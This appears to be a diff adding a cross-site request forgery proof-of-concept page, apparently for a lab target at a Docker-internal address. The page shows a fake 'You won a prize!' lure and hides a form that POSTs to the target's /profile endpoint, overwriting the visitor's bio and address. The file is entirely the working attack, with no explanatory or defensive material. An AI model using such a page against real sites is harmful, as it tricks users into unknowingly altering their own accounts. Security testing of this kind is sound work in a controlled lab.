@@ -1,0 +1,12 @@
+<!-- csrf_profile.html -->
+<html>
+  <body>
+    <h1>You won a prize! Please wait...</h1>
+    <form action="http://172.17.0.2:5000/profile" method="POST">
+      <input type="hidden" name="bio" value="I HAVE BEEN HACKED BY CSRF!" />
+      <input type="hidden" name="address" value="1337 Hacker Way" />
+      <!-- We don't need to provide all fields if the backend doesn't require them -->
+      <input type="submit" value="Click here if not redirected" />
+    </form>
+  </body>
+</html>
